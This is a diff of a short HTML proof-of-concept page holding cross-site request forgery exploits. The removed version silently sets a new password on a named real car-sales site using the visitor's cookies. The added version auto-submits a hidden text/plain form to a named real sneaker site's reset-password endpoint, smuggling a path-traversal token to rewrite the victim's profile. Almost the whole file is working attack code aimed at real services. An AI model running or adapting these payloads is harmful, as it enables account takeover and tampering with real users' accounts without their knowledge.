@@ -1,11 +1,22 @@
 <!doctype html>
+<meta charset="utf-8">
+<title>csrf</title>
+<pre id="log"></pre>
 <script>
-const url = "https://www.cargurus.com/Cars/myAccount/accountSettings?type=userPassword&_data=.%2Froutes%2Faccount-settings%2Froute";
-fetch(url, {
-  method: "POST",
-  mode: "no-cors",
-  credentials: "include",
-  headers: {"Content-Type": "text/plain;charset=UTF-8"},
-  body: JSON.stringify({password: "Q-6EfPX@x-Y4gCXf", oldPassword: null})
+const TARGET = 'https://www.sneakers.com/api/user/reset-password';
+const marker = (new URLSearchParams(location.search).get('marker') || 'csrfproofe').replace(/[^a-z]/gi, '');
+const payload = JSON.stringify({
+  token: '../users/me?user[username]=' + marker + '&user[name]=Csrf%20' + marker + '&z=',
+  password: 'x', newPassword: 'y', pad: ''
 });
+const form = document.createElement('form');
+form.method = 'POST'; form.action = TARGET; form.enctype = 'text/plain';
+const field = document.createElement('input');
+field.type = 'hidden';
+field.name = payload.slice(0, -2); // the JSON up to its final empty value
+field.value = '"}';               // closes it so the BFF parses pad as "="
+form.appendChild(field);
+document.body.appendChild(form);
+document.getElementById('log').textContent = 'POST ' + TARGET + '\n' + field.name + '=' + field.value;
+setTimeout(function () { form.submit(); }, 400);
 </script>
